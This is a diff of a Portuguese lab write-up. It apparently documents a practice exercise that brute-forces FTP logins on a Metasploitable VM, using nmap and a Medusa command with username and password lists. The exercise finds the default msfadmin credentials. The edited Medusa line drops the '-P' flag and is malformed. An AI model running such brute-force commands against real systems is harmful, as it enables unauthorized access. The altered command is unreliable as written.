@@ -37,7 +37,7 @@ nmap -sV -p 21,22,80,139,445 192.168.56.102
 Com a porta 21 aberta no Metasploitable, rodei o Medusa apontando para o módulo `ftp` usando as duas listas:
 
 ```bash
-medusa -h 192.168.56.102 -U usuarios.txt -Psenhas.txt -M ftp -t 6
+medusa -h 192.168.56.102 -U usuarios.txt -senhas.txt -M ftp -t 6
 ```
 
 Ele achou o usuário `msfadmin` e a senha `msfadmin`. Depois entrei pelo comando `ftp 192.168.56.102` no próprio terminal para confirmar que o login funcionava mesmo.
